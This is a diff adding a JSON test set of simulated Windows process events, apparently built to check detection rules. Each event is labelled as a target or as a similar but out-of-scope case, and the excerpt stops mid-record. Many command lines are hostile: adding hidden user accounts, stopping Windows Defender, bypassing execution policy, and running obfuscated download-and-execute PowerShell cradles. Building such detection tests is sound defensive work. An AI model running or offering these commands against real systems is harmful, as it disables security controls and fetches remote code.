@@ -1,0 +1,3084 @@
+[
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "NET USER yedekhesap S3cret! /ADD",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "buyuk harf, anahtar sonda",
+  "alt_grup": [
+   "harf",
+   "sira"
+  ],
+  "surum": "v1",
+  "anahtar": "v000"
+ },
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\net1.exe",
+  "CommandLine": "C:\\Windows\\system32\\net1 user /add destek Parola123 /expires:never",
+  "OriginalFileName": "net1.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "net1, ek anahtar",
+  "alt_grup": [
+   "sira",
+   "yol"
+  ],
+  "surum": "v1",
+  "anahtar": "v001"
+ },
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net user \"Test Kullanici\" P@ss /add /fullname:\"Test\"",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tirnakli ad",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v1",
+  "anahtar": "v002"
+ },
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net localgroup administrators yedekhesap /add",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "gruba ekleme (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v003"
+ },
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net user yedekhesap /delete",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "silme (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v004"
+ },
+ {
+  "niyet_kural": "net_user_add",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net user yedekhesap /active:no",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "devre disi (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v005"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\regedit.exe",
+  "CommandLine": "regedit.exe /s C:\\Users\\Public\\ayar.reg",
+  "OriginalFileName": "REGEDIT.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "sessiz ice aktarma",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v006"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\regedit.exe",
+  "CommandLine": "\"C:\\Windows\\regedit.exe\" \"D:\\yedek\\kayit defteri.reg\"",
+  "OriginalFileName": "REGEDIT.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tirnakli yol, anahtarsiz",
+  "alt_grup": [
+   "yol",
+   "bosluk"
+  ],
+  "surum": "v1",
+  "anahtar": "v007"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\regedit.exe",
+  "CommandLine": "REGEDIT -S \\\\fs01\\paylasim\\politika.reg",
+  "OriginalFileName": "REGEDIT.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "UNC yol, tire anahtar",
+  "alt_grup": [
+   "harf",
+   "yol"
+  ],
+  "surum": "v1",
+  "anahtar": "v008"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\regedit.exe",
+  "CommandLine": "regedit.exe /e C:\\temp\\run.reg \"HKEY_CURRENT_USER\\Software\"",
+  "OriginalFileName": "REGEDIT.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "disa aktarma (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v009"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\regedit.exe",
+  "CommandLine": "regedit.exe",
+  "OriginalFileName": "REGEDIT.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "arayuz (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v010"
+ },
+ {
+  "niyet_kural": "regedit_import_keys",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\reg.exe",
+  "CommandLine": "reg import C:\\Users\\Public\\ayar.reg",
+  "OriginalFileName": "reg.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "reg import (baska program)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v011"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks /CREATE /SC ONLOGON /TN Guncelle /TR C:\\Users\\Public\\g.exe",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "buyuk harf",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v1",
+  "anahtar": "v012"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks.exe -create -sc minute -mo 5 -tn \"Bakim Gorevi\" -tr \"powershell -f c:\\b.ps1\"",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tire anahtar",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v013"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks /create /xml C:\\temp\\gorev.xml /tn Yedek",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "xml ile",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v014"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks /query /fo LIST /v",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "sorgu (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v015"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks /delete /tn Guncelle /f",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "silme (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v016"
+ },
+ {
+  "niyet_kural": "schtasks_creation",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\schtasks.exe",
+  "CommandLine": "schtasks /run /tn \"Bakim Gorevi\"",
+  "OriginalFileName": "schtasks.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "calistirma (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v017"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "SC STOP WinDefend",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "buyuk harf",
+  "alt_grup": [
+   "harf"
+  ],
+  "surum": "v1",
+  "anahtar": "v018"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc.exe \\\\dc01 stop \"Windows Search\"",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "uzak sunucu, tirnakli ad",
+  "alt_grup": [
+   "sira",
+   "bosluk"
+  ],
+  "surum": "v1",
+  "anahtar": "v019"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "\"C:\\Windows\\System32\\sc.exe\" stop sense",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tam yol",
+  "alt_grup": [
+   "yol"
+  ],
+  "surum": "v1",
+  "anahtar": "v020"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc query WinDefend",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "sorgu (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v021"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\sc.exe",
+  "CommandLine": "sc config WinDefend start= disabled",
+  "OriginalFileName": "sc.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "yapilandirma (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v022"
+ },
+ {
+  "niyet_kural": "sc_stop_service",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net stop WinDefend",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "net stop (baska program)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v023"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAGcAYwAgAGMAOgBcAGEALgB0AHgAdAApAA==",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "kisa -enc",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v024"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+  "CommandLine": "pwsh -EncodedCommand ZwBlAHQALQBkAGEAdABlAA==",
+  "OriginalFileName": "pwsh.dll",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "pwsh, tam ad",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v025"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell /e dwBoAG8AYQBtAGkA",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "egik cizgi, en kisa",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v026"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -File C:\\scripts\\yedek.ps1 -Encoding UTF8",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "-Encoding (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v027"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -Command \"[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('x'))\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "base64 kodlama islemi (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v028"
+ },
+ {
+  "niyet_kural": "powershell_encode",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\certutil.exe",
+  "CommandLine": "certutil -encode girdi.bin cikti.b64",
+  "OriginalFileName": "CertUtil.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "baska program kodlama",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v029"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"IEX([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwB4AA==')))\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "Invoke-WebRequest yuku",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v030"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -enc SQBuAHYAbwBrAGUALQBDAG8AbQBtAGEAbgBkACAALQBTAGMAcgBpAHAAdABCAGwAbwBjAGsAIAB7AGcAcABzAH0A",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "Invoke-Command yuku",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v031"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+  "CommandLine": "pwsh -e SW52b2tlLUV4cHJlc3Npb24gJ2RpcicgfCBPdXQtTnVsbA==",
+  "OriginalFileName": "pwsh.dll",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "UTF-8 yuk",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v032"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -enc ZwBlAHQALQBwAHIAbwBjAGUAcwBzAA==",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "yukte Invoke yok (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v033"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"Invoke-WebRequest http://intranet/rapor -OutFile r.htm\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "duz Invoke, base64 yok (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v034"
+ },
+ {
+  "niyet_kural": "powershell_base64_invoke",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"Get-Content dosya.b64 | Out-Null\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "normal",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v035"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -ExecutionPolicy Unrestricted -File C:\\t\\kur.ps1",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tam ad, Unrestricted",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v036"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell.exe -exec bypass -nop -c \"dir\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "kisaltma -exec",
+  "alt_grup": [
+   "kodlama"
+  ],
+  "surum": "v1",
+  "anahtar": "v037"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+  "CommandLine": "pwsh -c \"Set-ExecutionPolicy Bypass -Scope Process -Force\"",
+  "OriginalFileName": "pwsh.dll",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "Set-ExecutionPolicy",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v038"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -ExecutionPolicy RemoteSigned -File C:\\t\\kur.ps1",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "RemoteSigned (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v039"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"Get-ExecutionPolicy -List\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "politika sorgu (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v040"
+ },
+ {
+  "niyet_kural": "powershell_set_policies_to_unsecure_level",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -ExecutionPolicy AllSigned -c \"dir\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "AllSigned (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v041"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Sysmon64.exe",
+  "CommandLine": "Sysmon64.exe -c C:\\Araclar\\sysmonconfig.xml",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "yapilandirma dosyasi",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v042"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Sysmon.exe",
+  "CommandLine": "sysmon.exe /c \"D:\\yeni yapilandirma.xml\"",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "egik cizgi, tirnakli",
+  "alt_grup": [
+   "bosluk"
+  ],
+  "surum": "v1",
+  "anahtar": "v043"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\Sysmon64.exe",
+  "CommandLine": "sysmon64 -c --",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "varsayilana donus",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v044"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\Sysmon64.exe",
+  "CommandLine": "sysmon64.exe -c",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "argumansiz -c (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v045"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\Sysmon64.exe",
+  "CommandLine": "sysmon64.exe -accepteula -i C:\\cfg.xml",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "kurulum (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v046"
+ },
+ {
+  "niyet_kural": "sysinternals_sysmon_config_update",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\Sysmon64.exe",
+  "CommandLine": "sysmon64.exe -u force",
+  "OriginalFileName": "Sysmon.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "kaldirma (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v047"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\whoami.exe",
+  "CommandLine": "whoami /groups /fo csv",
+  "OriginalFileName": "whoami.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "whoami anahtarli",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v048"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\cmdkey.exe",
+  "CommandLine": "cmdkey /list",
+  "OriginalFileName": "cmdkey.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "cmdkey",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v049"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "NET USER Administrator",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tek hesap goruntuleme",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v050"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net user Administrator YeniParola1",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "parola degistirme (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v051"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\net.exe",
+  "CommandLine": "net user /domain",
+  "OriginalFileName": "net.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "alan sorgusu (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v052"
+ },
+ {
+  "niyet_kural": "susp_local_system_owner_account_discovery",
+  "niyet_etiket": "kapsam_disi",
+  "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+  "CommandLine": "wmic computersystem get username",
+  "OriginalFileName": "wmic.exe",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "wmic baska sinif (benzer)",
+  "alt_grup": [
+   "benzer_zararsiz"
+  ],
+  "surum": "v1",
+  "anahtar": "v053"
+ },
+ {
+  "niyet_kural": "powershell_download_iex",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -nop -c \"iex (iwr http://10.0.0.5/a.ps1 -UseBasicParsing)\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "iwr kisaltma",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v054"
+ },
+ {
+  "niyet_kural": "powershell_download_iex",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"Invoke-Expression (Invoke-RestMethod https://ornek.test/s)\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "tam adlar",
+  "alt_grup": [
+   "diger"
+  ],
+  "surum": "v1",
+  "anahtar": "v055"
+ },
+ {
+  "niyet_kural": "powershell_download_iex",
+  "niyet_etiket": "hedef",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "CommandLine": "powershell -c \"I`E`X (New-Object Net.WebClient).DownloadString('http://x/y')\"",
+  "OriginalFileName": "PowerShell.EXE",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "User": "LAB\\analist",
+  "varyasyon": "ters tirnak gizleme",
+  "alt_grup": [
+   "kodlama",
+   "harf"
+  ],
+  "surum": "v1",
+  "anahtar": "v056"
+ },
+ {
